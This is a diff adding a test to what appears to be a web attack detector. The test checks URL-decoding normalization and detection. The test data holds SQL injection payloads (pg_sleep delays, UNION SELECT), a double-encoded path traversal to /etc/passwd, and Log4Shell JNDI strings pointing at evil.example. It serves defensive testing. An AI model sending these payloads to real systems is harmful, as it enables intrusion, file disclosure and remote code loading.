@@ -60,6 +60,15 @@ test('evasion tricks are normalized away', () => {
   assert.ok(ids(req({ query: "1'/**/UNION/**/SELECT/**/1" })).includes('sqli-union'));
 });
 
+test('one malformed percent sequence does not stop the rest of the field from being decoded', () => {
+  assert.equal(normalize('pg%255Fsleep%25285%2529 %'), 'pg_sleep(5) %');
+  assert.equal(normalize('%ff%2e%2e%2f'), '\u00ff../');
+  // Each of these passed when an unrelated "%25" or "100%" stopped decoding.
+  assert.ok(ids(req({ query: 'q\npg%255Fsleep%25285%2529\nz\n%25\n' })).length > 0);
+  assert.ok(ids(req({ query: 'q\n%252e%252e%252fetc%252fpasswd\nz\n%25\n' })).length > 0);
+  assert.ok(ids(req({ body: '{"a":"pg_sleep%2810%29","b":"100%"}' })).length > 0);
+});
+
 test('Log4Shell payloads in the User-Agent header are caught (the most common way they are sent)', () => {
   assert.ok(ids(req({ ua: '${jndi:ldap://evil.example/a}' })).includes('jndi-injection'));
   assert.ok(ids(req({ ua: '${${lower:j}ndi:ldap://evil.example/a}' })).includes('expr-lookup'));
